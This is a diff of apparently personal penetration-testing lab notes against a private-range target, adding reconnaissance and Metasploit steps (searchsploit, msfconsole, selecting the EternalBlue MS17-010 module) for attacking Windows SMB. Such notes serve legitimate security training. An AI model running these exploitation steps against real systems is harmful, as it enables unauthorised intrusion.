@@ -1,4 +1,4 @@
-Target IP Address: 10.49.158.28
+Target IP Address: 10.49.129.51
 
 #1 Reconnissance 
 -> whoami
@@ -21,3 +21,7 @@ using nmap
 
 -> searchsploit smb windows 10.49.158.28 
 (MS17-010 AKA Eternal blue)
+
+ -> msfconsole
+ -> search eternalblue
+ -> use 0
